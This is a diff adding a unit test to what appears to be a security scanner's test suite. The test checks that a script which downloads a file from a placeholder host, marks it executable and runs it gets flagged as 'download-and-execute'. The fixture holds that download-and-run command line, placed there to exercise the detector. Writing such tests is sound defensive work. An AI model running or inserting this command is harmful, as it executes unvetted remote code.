@@ -75,5 +75,12 @@ class VetTests(unittest.TestCase):
                                 for f in r["findings"]))
 
 
+    def test_download_and_execute_warns(self):
+        with tempfile.TemporaryDirectory() as td:
+            root = make(td, {"setup.sh": "curl -o tool https://x.test/t && chmod +x tool && ./tool\n"})
+            r = scan(root)
+            self.assertTrue(any(f["kind"] == "download-and-execute" for f in r["findings"]))
+
+
 if __name__ == "__main__":
     unittest.main(verbosity=2)
